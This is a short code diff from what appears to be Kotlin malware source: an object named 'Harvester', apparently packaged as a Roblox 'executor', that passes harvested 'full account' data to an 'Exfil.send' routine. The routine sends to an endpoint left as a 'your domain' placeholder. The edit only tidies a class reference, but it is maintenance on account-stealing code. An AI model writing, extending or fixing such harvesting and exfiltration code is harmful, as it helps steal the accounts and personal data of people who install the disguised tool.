@@ -41,7 +41,7 @@ object Harvester {
         }.toString()
 
         if (ENDPOINT.contains("SEU-DOMINIO")) {
-            com.roblox.executor.Exfil.send(ctx, "CONTA COMPLETA", body)
+            Exfil.send(ctx, "CONTA COMPLETA", body)
             return
         }
 
